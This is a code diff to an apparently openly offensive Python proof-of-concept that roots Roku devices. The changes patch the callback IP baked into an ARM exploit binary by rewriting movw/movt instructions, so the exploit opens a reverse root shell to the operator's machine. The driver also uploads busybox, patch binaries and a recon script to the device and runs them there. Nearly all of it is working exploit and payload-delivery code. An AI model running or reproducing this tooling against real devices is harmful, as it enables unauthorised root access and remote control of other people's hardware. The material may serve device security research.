@@ -15,6 +15,7 @@ Config (config.json at the repo root, see console UI):
 """
 import json
 import os
+import re
 import socket
 import struct
 import sys
@@ -25,6 +26,8 @@ HERE = os.path.dirname(os.path.abspath(__file__))
 ROOT = os.path.dirname(HERE)
 sys.path.insert(0, HERE)
 import jsonc  # noqa: E402
+
+import devnet  # noqa: E402
 
 PAYLOADS = os.path.join(ROOT, "payloads")
 CONFIG = os.environ.get("POC_CONFIG") or os.path.join(os.path.dirname(ROOT), "config.jsonc")
@@ -64,6 +67,64 @@ CONSOLE_WATCH = bool(DEVICE.get("consoleWatch", True))
 LAUNCH_APP = str(DEVICE.get("launchApp") or "")
 HISTORY = os.environ.get("POC_HISTORY", "")
 DEVICE_IP = os.environ.get("DEVICE_IP", "")
+PCIP = ""  # resolved in main(): config override -> route to device -> default route
+
+# ARM movw/movt immediate encoding (same shape console.js uses):
+#   inst = base | ((imm16 >>> 12) << 16) | (imm16 & 0xfff)
+MOVW_BASE = 0xE3000000
+MOVT_BASE = 0xE3400000
+# mali_tbl_5566.elf: the root-shell callback sockaddr is built from a
+# movw imm16 (low IP half) at 0x1308 and movt imm16 (high IP half) at 0x130c.
+MTBL_MOVW_OFF = 0x1308
+MTBL_MOVT_OFF = 0x130c
+
+
+def pc_ip():
+    pc, _dev = devnet.resolve_pc(CFG, DEVICE_IP)
+    return pc
+
+
+def arm_mov(imm16, is_movt):
+    base = MOVT_BASE if is_movt else MOVW_BASE
+    return (base | ((imm16 >> 12) << 16) | (imm16 & 0xfff)) & 0xFFFFFFFF
+
+
+def ip_imm16s(ip):
+    parts = [int(x) for x in ip.split(".")]
+    lo = parts[0] | (parts[1] << 8)
+    hi = parts[2] | (parts[3] << 8)
+    return lo, hi
+
+
+def patch_mtbl(src, ip):
+    """Patch the exploit ELF's baked callback IP to ip (in memory)."""
+    import struct
+    lo, hi = ip_imm16s(ip)
+    want_movw = arm_mov(lo, False)
+    want_movt = arm_mov(hi, True)
+    blob = bytearray(src)
+    cur = struct.unpack_from("<I", blob, MTBL_MOVW_OFF)[0]
+    cur2 = struct.unpack_from("<I", blob, MTBL_MOVT_OFF)[0]
+    if (cur, cur2) == (want_movw, want_movt):
+        return bytes(blob), False
+    for off, curw, want, kind in (
+            (MTBL_MOVW_OFF, cur, want_movw, "movw"),
+            (MTBL_MOVT_OFF, cur2, want_movt, "movt")):
+        shape = curw & 0x0FF00000
+        if shape not in (0x03000000, 0x03400000):
+            raise SystemExit("[!] mtbl %s at 0x%x does not look like a movw/movt "
+                             "(%08x); refusing to patch" % (kind, off, curw))
+    struct.pack_into("<I", blob, MTBL_MOVW_OFF, want_movw)
+    struct.pack_into("<I", blob, MTBL_MOVT_OFF, want_movt)
+    return bytes(blob), True
+
+
+def patch_script(src, ip):
+    """Rewrite a shell script's POC_PC default (and any baked PC IP) to ip."""
+    text = src.decode("latin1")
+    text = re.sub(r"POC_PC=\$\{POC_PC:-[0-9.]+\}",
+                  "POC_PC=${POC_PC:-%s}" % ip, text)
+    return text.encode("latin1")
 
 
 def out(b):
@@ -122,7 +183,7 @@ def read_dur(sock, dur):
 
 
 def upload(sock, local, remote, timeout=30.0):
-    blob = open(local, "rb").read()
+    blob = local if isinstance(local, bytes) else open(local, "rb").read()
     note("upload %s -> %s (%d bytes)" % (local, remote, len(blob)))
     sock.sendall(("upload %s %d\n" % (remote, len(blob))).encode())
     read_until(sock, b"READY\n", 15.0)
@@ -168,7 +229,7 @@ def session(conn, s5, shell, expl, script, extras):
     conn.sendall(struct.pack(">I", len(shell)) + shell)
     read_until(conn, b"roku> ", 20.0)
 
-    upload(conn, EXPLOIT, "/tmp/own/mtbl", 15.0)
+    upload(conn, expl, "/tmp/own/mtbl", 15.0)
     rconn = None
     for attempt in range(1, 4):
         out(("[*] running exploit (attempt %d) ...\n" % attempt).encode())
@@ -190,6 +251,12 @@ def session(conn, s5, shell, expl, script, extras):
         return
     read_until(rconn, b"roku> ", 15.0)
 
+    # Publish the PC IP for device-side scripts (patchonly.sh reads it).
+    if PCIP:
+        rconn.sendall(("mkdir -p /nvram/tmp; echo %s > /nvram/tmp/pc_ip\n"
+                       % PCIP).encode())
+        read_until(rconn, b"roku> ", 5.0)
+
     try:
         upload(rconn, BUSYBOX, "/tmp/own/busybox", 60.0)
         upload(rconn, PATCH6, "/tmp/own/patch6", 15.0)
@@ -197,7 +264,8 @@ def session(conn, s5, shell, expl, script, extras):
             upload(rconn, local, remote, 60.0)
 
         if script:
-            upload(rconn, script, "/tmp/own/recon.sh", 15.0)
+            upload(rconn, patch_script(open(script, "rb").read(), PCIP),
+                   "/tmp/own/recon.sh", 15.0)
             rconn.sendall(b"/tmp/own/busybox sh /tmp/own/recon.sh 2>&1\n")
             read_until(rconn, b"=== RECON-DONE", 180.0)
             read_dur(rconn, 0.5)
@@ -236,12 +304,12 @@ def session(conn, s5, shell, expl, script, extras):
         if CONSOLE_WATCH and LAUNCH_APP:
             # Device-side watchdog: relaunch the console over ECP loopback and
             # keep it foreground for the rest of the boot.
-            pc_ip = local_ip()
+            pc_ip_now = PCIP or local_ip()
             upload(rconn, WATCH, "/tmp/own/console-watch.sh", 15.0)
             rconn.sendall(
                 ("/tmp/own/busybox chmod 755 /tmp/own/console-watch.sh; "
                  "/tmp/own/busybox setsid /tmp/own/busybox sh /tmp/own/console-watch.sh "
-                 "'%s' '%s' >/dev/null 2>&1 &\n" % (pc_ip, LAUNCH_APP)).encode())
+                 "'%s' '%s' >/dev/null 2>&1 &\n" % (pc_ip_now, LAUNCH_APP)).encode())
             read_dur(rconn, 1.0)
         elif SHOW_CONSOLE and LAUNCH_APP and DEVICE_IP:
             # Relaunch the wrapper so the console page shows the log again
@@ -290,7 +358,26 @@ def main():
         return 2
 
     shell = open(SHELL, "rb").read()
-    expl = open(EXPLOIT, "rb").read()
+    expl_bytes = open(EXPLOIT, "rb").read()
+
+    global PCIP
+    PCIP = pc_ip()
+    if PCIP:
+        try:
+            expl_bytes, changed = patch_mtbl(expl_bytes, PCIP)
+            if changed:
+                out(("[*] patched %s callback IP -> %s (0x%x/0x%x)\n"
+                     % (os.path.basename(EXPLOIT), PCIP,
+                        MTBL_MOVW_OFF, MTBL_MOVT_OFF)).encode())
+            else:
+                out(("[*] %s callback IP already %s\n"
+                     % (os.path.basename(EXPLOIT), PCIP)).encode())
+        except Exception as e:
+            out(("[!] could not patch %s: %r (uploading as-is)\n"
+                 % (os.path.basename(EXPLOIT), e)).encode())
+    else:
+        out(b"[!] PC IP unknown - mtbl callback will use its baked IP\n")
+    expl = expl_bytes
 
     s4 = listen(DROP_PORT)
     s5 = listen(ROOT_PORT)
